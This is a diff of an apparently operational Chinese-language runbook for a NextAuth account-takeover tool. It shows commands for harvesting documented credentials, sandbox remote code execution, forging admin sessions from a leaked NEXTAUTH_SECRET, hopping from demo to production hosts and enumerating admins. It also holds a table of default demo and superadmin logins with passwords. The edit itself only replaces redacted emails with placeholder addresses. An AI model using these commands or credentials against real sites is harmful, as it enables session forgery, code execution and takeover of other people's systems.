@@ -40,9 +40,9 @@ python3 tools/ops/tg_nextauth_takeover.py doc-creds --base https://目标 --case
 python3 tools/ops/tg_nextauth_takeover.py sandbox-rce --base https://目标 --case <案卷> \
  --cookie "$ADMIN_COOKIE"
 python3 tools/ops/tg_nextauth_takeover.py forge-session --base https://目标 --case <案卷> \
- --secret "$NEXTAUTH_SECRET" --email <EMAIL-REDACTED>
+ --secret "$NEXTAUTH_SECRET" --email admin@example.com
 python3 tools/ops/tg_nextauth_takeover.py hop --base https://演示 --case <案卷> \
- --secret "$NEXTAUTH_SECRET" --email <EMAIL-REDACTED> \
+ --secret "$NEXTAUTH_SECRET" --email admin@example.com \
  --targets https://生产
 python3 tools/ops/tg_nextauth_takeover.py admin-enum --base https://目标 --case <案卷> \
  --cookie "$ADMIN_COOKIE"
@@ -63,9 +63,9 @@ python3 tools/ops/tg_nextauth_takeover.py verify-bot --case <案卷> --token "$B
 
 | 类型 | 候选 |
 |------|------|
-| 文档演示 | `<EMAIL-REDACTED>` / `123456` |
-| 演示 admin | `<EMAIL-REDACTED>` / `kkajfio!#k` |
-| 超管占位 | `<EMAIL-REDACTED>` / `jasjwe#k!` |
+| 文档演示 | `test@gmail.com` / `123456` |
+| 演示 admin | `admin@demo.local` / `kkajfio!#k` |
+| 超管占位 | `admin@yourdomain.com` / `jasjwe#k!` |
 
 ## 不要和这些卡混
 
